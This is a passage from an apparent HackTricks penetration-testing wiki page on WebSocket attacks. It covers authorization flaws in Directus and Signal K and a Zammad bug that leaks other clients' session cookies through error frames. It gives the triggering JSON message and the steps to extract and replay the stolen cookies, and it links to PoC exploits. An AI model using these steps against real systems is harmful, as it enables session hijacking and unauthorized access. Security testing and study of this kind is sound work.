+- maintenance / rollback logs containing **`../` traversal sequences** or execution of scripts from writable paths such as `/tmp` or `/var/tmp`
+
+## [Race Conditions](https://hacktricks.wiki/pentesting-web/websocket-attacks.html\#race-conditions)
+
+Race Conditions in WebSockets are also a thing, [check this information to learn more](https://hacktricks.wiki/pentesting-web/race-condition.html#rc-in-websockets).
+
+## [Other vulnerabilities](https://hacktricks.wiki/pentesting-web/websocket-attacks.html\#other-vulnerabilities)
+
+As Web Sockets are a mechanism to **send data to server side and client side**, depending on how the server and client handles the information, **Web Sockets can be used to exploit several other vulnerabilities like XSS, SQLi or any other common web vuln using input of s user from a websocket.**
+
+### [Authorization state after a failed in-band login](https://hacktricks.wiki/pentesting-web/websocket-attacks.html\#authorization-state-after-a-failed-in-band-login)
+
+Where an anonymous WebSocket accepts an in-band `auth` message, compare a read-only request against an object you control on fresh public and valid low-privilege connections. On the public connection, send an invalid token and repeat the read **on the same socket**; also check what happens when an authenticated token expires. Compare errors and returned records, rather than treating an authentication error frame as proof that the socket closed or kept its original permissions. In Directus public WebSocket REST mode, failure or expiry left the socket open but replaced its public authorization context with `null`, which item handlers treated as a trusted internal call. This exposed user-defined collections, not system collections; the public mode is not the default authentication setting.[\[30\]](https://hacktricks.wiki/pentesting-web/websocket-attacks.html#references)
+
+### [Cached WebSocket events without recipient authorization](https://hacktricks.wiki/pentesting-web/websocket-attacks.html\#cached-websocket-events-without-recipient-authorization)
+
+Event streams may replay cached notifications immediately after connection. With a second test account, compare the initial frames on an unauthenticated or read-only socket with those on an authorized socket, including any documented event-stream option. Check whether the replay reveals the other account’s request IDs, resource IDs, client identifiers, or metadata before that account sends any new event. Signal K replayed cached access-request events to read-only clients, including unauthenticated clients when read-only access was enabled.[\[31\]](https://hacktricks.wiki/pentesting-web/websocket-attacks.html#references)
+
+An ID disclosed in an event may also be accepted by an HTTP status or detail endpoint, but that is a **separate** [object-authorization check](https://hacktricks.wiki/pentesting-web/idor.html). Confirm each gate independently with test-account requests.[\[31\]](https://hacktricks.wiki/pentesting-web/websocket-attacks.html#references)
+
+### [Error-based disclosure of other WebSocket clients’ sessions](https://hacktricks.wiki/pentesting-web/websocket-attacks.html\#error-based-disclosure-of-other-websocket-clients-sessions)
+
+A WebSocket event dispatcher can leak **other connections’** secrets without cross-site WebSocket hijacking. In Zammad, a class-level `@clients` registry holds each connection’s request headers, including `Cookie`. The dispatcher passes that whole registry into event objects. The valid `Sessions::Event::Base` class has no `run` method, so sending `{"event":"base"}` to `/ws` raises `NoMethodError`; Ruby includes the receiver’s instance variables in the exception, and the server returns that error to the sender. This exposes cookies from clients connected at that moment, even when the sender has no authenticated session.[\[27\]](https://hacktricks.wiki/pentesting-web/websocket-attacks.html#references)
+
+For an authorized test, open your own WebSocket connection, send the JSON event, and inspect **error frames**, not just normal event data. Extract `Cookie` values from the serialized client records, then replay each candidate against an identity endpoint such as Zammad’s `GET /api/v1/users/me` to distinguish live sessions and identify their roles. A privileged session may also need a fresh CSRF token before state-changing HTTP requests. The published PoC supplies a random attacker cookie, matches the target’s `_zammad_session` cookie name, and prefers an administrator session; it cannot harvest a victim cookie unless an authenticated victim is connected to `/ws`. This is [session takeover](https://hacktricks.wiki/pentesting-web/account-takeover.html) through server-side state disclosure, not a browser-origin bypass.[\[28\]](https://hacktricks.wiki/pentesting-web/websocket-attacks.html#references)
+
+DIVD reports exploitable Zammad versions 6.3.0–6.5.4; it observed the underlying flaw in 7.0.0–7.1.3 but reported that environmental conditions prevented exploitation there.[\[26\]](https://hacktricks.wiki/pentesting-web/websocket-attacks.html#references)
+
+## [**WebSocket Smuggling**](https://hacktricks.wiki/pentesting-web/websocket-attacks.html\#websocket-smuggling)
+
+This vulnerability could allow you to **bypass reverse proxies restrictions** by making them believe that a **websocket communication was stablished** (even if it isn’t true). This could allow an attacker to **access hidden endpoints**. For more information check the following page:
+
+[Upgrade Header Smuggling](https://hacktricks.wiki/pentesting-web/h2c-smuggling.html)
+
+## [References](https://hacktricks.wiki/pentesting-web/websocket-attacks.html\#references)
+
+- \[1\] [Intercepting and modifying WebSocket messages – PortSwigger Web Security Academy](https://portswigger.net/web-security/websockets#intercepting-and-modifying-websocket-messages)
+- \[2\] [Cross-Site WebSocket Hijacking: Exploitation in 2025 – IncludeSecurity Blog](https://blog.includesecurity.com/2025/04/cross-site-websocket-hijacking-exploitation-in-2025/)
+- \[3\] [Gitpod Remote Code Execution Vulnerability via WebSockets – Snyk](https://snyk.io/blog/gitpod-remote-code-execution-vulnerability-websockets/)
+- \[4\] [WebSocket Turbo Intruder: Unearthing the WebSocket Goldmine](https://portswigger.net/research/websocket-turbo-intruder-unearthing-the-websocket-goldmine)
+- \[5\] [WebSocket Turbo Intruder – BApp Store](https://portswigger.net/bappstore/ba292c5982ea426c95c9d7325d9a1066)
+- \[6\] [WebSocketTurboIntruder – GitHub](https://github.com/d0ge/WebSocketTurboIntruder)
+- \[7\] [Turbo Intruder background](https://portswigger.net/research/turbo-intruder-embracing-the-billion-request-attack)
+- \[8\] [Server-side prototype pollution – safe detection methods](https://portswigger.net/research/server-side-prototype-pollution#safe-detection-methods-for-manual-testers)
+- \[9\] [WS RaceCondition PoC (Java)](https://github.com/redrays-io/WS_RaceCondition_PoC)
+- \[10\] [RaceConditionExample.py](https://github.com/d0ge/WebSocketTurboIntruder/blob/main/src/main/resources/examples/RaceConditionExample.py)
+- \[11\] [PingOfDeathExample.py](https://github.com/d0ge/WebSocketTurboIntruder/blob/main/src/main/resources/examples/PingOfDeathExample.py)
+- \[12\] [When WebSockets Lead to RCE in CurseForge](https://elliott.diy/blog/curseforge/)
+- \[13\] [Two CVEs, Zero Ego: A Mailpit Story](https://rosecurify.com/two-cves-zero-ego-a-mailpit-story/)
+- \[14\] [How I Hacked a Live Chatbot and Earned My First $$$$ (4-Digit) Bounty](https://medium.com/@lazysharaf/how-i-hacked-a-live-chatbot-and-earned-my-first-4-digit-bounty-5c43c8891741)
+- \[15\] [RabbitMQ Web MQTT Plugin](https://www.rabbitmq.com/docs/next/web-mqtt)
+- \[16\] [RabbitMQ Web STOMP Plugin](https://www.rabbitmq.com/docs/web-stomp)
+- \[17\] [Rapid7 MDR Team Discovers New SonicWall SMA1000 Zero Days being Actively Exploited (CVE-2026-15409, CVE-2026-15410)](https://www.rapid7.com/blog/post/etr-rapid7-mdr-team-discovers-new-sonicwall-sma1000-zero-days-being-actively-exploited-cve-2026-15409-cve-2026-15410/)
+- \[18\] [SonicWall Security Advisory SNWLID-2026-0008](https://psirt.global.sonicwall.com/vuln-detail/SNWLID-2026-0008)
+- \[19\] [rapid7-CVE-2026-15409 PoC](https://github.com/remmons-r7/rapid7-CVE-2026-15409)
+- \[20\] [Cross-Site WebSocket Hijacking (CSWSH)](https://infosecwriteups.com/cross-site-websocket-hijacking-cswsh-ce2a6b0747fc)
+- \[21\] [Fuzzing WebSockets with Backslash Powered Scanner](https://arete06.com/posts/fuzzing-ws/#adding-websocket-support-to-backslash-powered-scanner)
+- \[22\] [security.humanativaspa.it - Extending Burp Suite For Fun And Profit The Montoya Way Part 3](https://security.humanativaspa.it/extending-burp-suite-for-fun-and-profit-the-montoya-way-part-3)
+- \[23\] [MDN - `Set-Cookie`: default `SameSite=Lax` and the two-minute compatibility window](https://developer.mozilla.org/en-US/docs/Web/HTTP/Reference/Headers/Set-Cookie#samesitesamesite-value)
+- \[24\] [Chrome 147 release notes: Local network access restrictions for WebSockets](https://developer.chrome.com/release-notes/147)
+- \[25\] [Local Network Access specification](https://wicg.github.io/local-network-access/)
+- \[26\] [DIVD Zammad vulnerability case](https://csirt.divd.nl/cases/DIVD-2026-00015/)
+- \[27\] [Horizon3.ai – Zammad session leak to RCE](https://horizon3.ai/attack-research/disclosures/cve-2026-102489-zammad-session-leak-rce/)
+- \[28\] [Horizon3.ai Zammad exploit PoC](https://raw.githubusercontent.com/horizon3ai/CVE-2026-102489/main/CVE-2026-102489.py)
+- \[29\] [wscat usage and Origin option](https://github.com/websockets/wscat)
+- \[30\] [Directus security advisory: failed WebSocket authentication changes authorization state](https://github.com/directus/directus/security/advisories/GHSA-97xr-jchp-xm3c)
+- \[31\] [Signal K security advisory: cached WebSocket events and access-request polling](https://github.com/SignalK/signalk-server/security/advisories/GHSA-fq56-hvg6-wvm5)
+- \[32\] [WHATWG WebSockets Standard: opening handshake and credentials](https://websockets.spec.whatwg.org/#websocket-opening-handshake)
+
+> Tip
+>
+> **Learn & practice hacking with HackTricks Training:**
+>
+> [![](https://hacktricks.wiki/images/arte-badge-v1.webp)**AWS (ARTE)**](https://hacktricks-training.com/courses/arte "AWS Red Team Expert (ARTE)") · [![](https://hacktricks.wiki/images/grte-badge-v1.webp)**GCP (GRTE)**](https://hacktricks-training.com/courses/grte "GCP Red Team Expert (GRTE)") · [![](https://hacktricks.wiki/images/azrte-badge-v1.webp)**Azure (AzRTE)**](https://hacktricks-training.com/courses/azrte "Azure Red Team Expert (AzRTE)") · [![](https://hacktricks.wiki/images/krte-badge-v1.webp)**Kubernetes (KRTE)**](https://hacktricks-training.com/courses/krte "Kubernetes Red Team Expert (KRTE)") · [![](https://hacktricks.wiki/images/lhe-badge-v1.webp)**Linux privesc (LHE)**](https://hacktricks-training.com/courses/lhe "Linux Hardening Expert (LHE) — Linux privilege escalation") · [![](https://hacktricks.wiki/images/lee-badge-v1.webp)**Linux exploitation (LEE)**](https://hacktricks-training.com/courses/lee "Linux Exploitation Expert (LEE)")
+>
+> [**Explore all courses →**](https://hacktricks-training.com/courses/)
+>
+> Support HackTricks
+>
+> - Check the [**subscription plans**](https://github.com/sponsors/carlospolop)!
+> - **Join the** 💬 [**Discord group**](https://discord.gg/hRep4RUj7f), the [**telegram group**](https://t.me/peass), **follow** [**@hacktricks\_live**](https://twitter.com/hacktricks_live) on **X/Twitter**, or check the [**LinkedIn page**](https://www.linkedin.com/company/hacktricks/) and [**YouTube channel**](https://www.youtube.com/@hacktricks_LIVE).
+> - **Share hacking tricks by submitting PRs to the** [**HackTricks**](https://github.com/carlospolop/hacktricks) and [**HackTricks Cloud**](https://github.com/carlospolop/hacktricks-cloud) github repos.
+
+[Sponsored![Beaki - Food that fits you](https://hacktricks.wiki/images/beaki-icon.png)Beaki - Food that fits you**Beaki** turns barcodes, meal photos, supermarket shelves and restaurant menus into personalized nutrition guidance. Track calories and macros, get explainable scores based on your goals, diet, allergies and health profile, and build meal plans that fit you. Start free on Android and iPhone.Download free](https://www.beaki.app/?utm_source=hacktricks&utm_medium=display&utm_campaign=hacktricks)
